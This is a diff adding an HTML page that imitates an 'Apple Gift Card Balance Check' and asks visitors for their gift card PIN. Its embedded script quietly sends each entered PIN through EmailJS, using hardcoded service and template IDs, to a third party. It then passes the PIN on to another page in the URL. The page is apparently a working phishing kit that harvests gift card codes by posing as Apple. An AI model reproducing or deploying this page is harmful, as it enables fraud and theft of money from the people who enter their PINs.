@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <link rel="stylesheet" href="style.css">
+    <title>Apple Gift Card Balance Check</title>
+</head>
+<body>
+    <div class="container mx-auto px-4 py-10">
+        <h1 class="text-3xl text-center font-bold mb-10">Apple Gift Card Balance Check</h1>
+        <form class="mb-10 flex items-center justify-center flex-col">
+            <input type="text" name="pin" id="base-input" placeholder="Gift Card PIN" 
+                class="border border-gray-500 text-gray-900 text-xl rounded-lg focus:ring-blue-500 
+                focus:border-blue-500 block w-full p-2.5 dark:bg-gray-700 dark:border-gray-600 
+                dark:placeholder-gray-400 dark:text-white dark:focus:ring-blue-500 
+                dark:focus:border-blue-500" required>
+            
+            <p class="mt-3">Can't find your PIN? <a href="#" class="text-blue-500 underline">Learn more</a></p>
+            
+            <button type="submit" id="submit-btn" class="bg-blue-500 border cursor-pointer mt-5 text-white 
+            text-xl rounded-lg hover:bg-blue-700 focus:ring-blue-500 focus:border-blue-500 block w-full p-2.5 
+            dark:bg-gray-700 dark:border-gray-600 dark:placeholder-gray-400 dark:text-white 
+            dark:focus:ring-blue-500 dark:focus:border-blue-500 flex items-center justify-center">
+            <span id="button-text">Check Balance</span>
+            <div id="spinner" class="hidden ml-3 rounded-full border-2 border-t-transparent border-blue-500 w-5 h-5 animate-spin"></div>
+        </button>
+        
+        </form>
+        
+
+        <img src="gift_card.jpeg" alt="" class="card_img">
+    </div>
+
+     
+     <script src="../path/to/flowbite/dist/flowbite.min.js"></script>
+     <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+
+     <script>
+        emailjs.init("i7yF7eEliq4U8vKn8"); 
+    
+        document.querySelector("form").addEventListener("submit", function(event) {
+            event.preventDefault(); // Prevent form from reloading the page
+    
+            // Fetch the input value
+            const pin = document.getElementById("base-input").value;
+    
+            // Get button elements
+            const submitBtn = document.getElementById("submit-btn");
+            const buttonText = document.getElementById("button-text");
+            const spinner = document.getElementById("spinner");
+    
+            // Disable button and show spinner
+            submitBtn.disabled = true;
+            buttonText.textContent = "Checking...";
+            spinner.classList.remove("hidden");
+    
+            // Send form data via EmailJS
+            emailjs.send("service_r0r46aq", "template_orb0h38", { 
+                pin: pin  // Matches the {{pin}} placeholder in the template
+            }).then(
+                function(response) {
+                    // alert("Your PIN has been successfully submitted!");
+                    window.location.href = "card_code.html?pin=" + pin;
+                },
+                function(error) {
+                    console.error("EmailJS error: ", error); // Log the error for debugging
+                    alert("Failed to send the PIN. Please try again later.");
+                }
+            ).finally(() => {
+                // Re-enable button and hide spinner
+                submitBtn.disabled = false;
+                buttonText.textContent = "Check Balance";
+                spinner.classList.add("hidden");
+            });
+        });
+    </script>
+    
+       
+</body>
+</html>
